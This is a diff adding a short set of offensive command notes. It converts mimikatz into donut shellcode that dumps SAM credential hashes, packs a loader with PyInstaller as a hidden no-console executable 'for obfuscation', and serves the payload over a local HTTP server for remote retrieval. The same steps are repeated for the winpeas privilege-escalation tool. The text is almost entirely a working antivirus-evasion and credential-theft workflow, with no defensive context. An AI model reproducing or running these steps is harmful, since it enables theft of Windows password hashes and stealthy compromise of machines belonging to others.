@@ -1,0 +1,15 @@
+go-donut -f 1 -o kittykatz.bin -p "privilege::debug token::elevate lsadump::sam" -i mimikatz.exe
+
+#For Obfuscation
+python -m PyInstaller main.py --onefile --noconsole
+
+#ONE IMPORTANT THING TO REMEMBER Just Make Sure Your kittykatz.exe and kittykatz.bin Are In The Same Location And You Are Also In The
+Same Folder Where These Files Are And Don't Close The Server
+
+python3 -m http.server 80
+
+go-donut -f 1 -o peas.bin -i winpeas.exe
+
+python -m PyInstaller main.py --onefile --noconsole
+
+#FOLLOW THE EXECT SAME STEPS THAT YOU DID IN THE MIMIKATZ OBFUSCATION
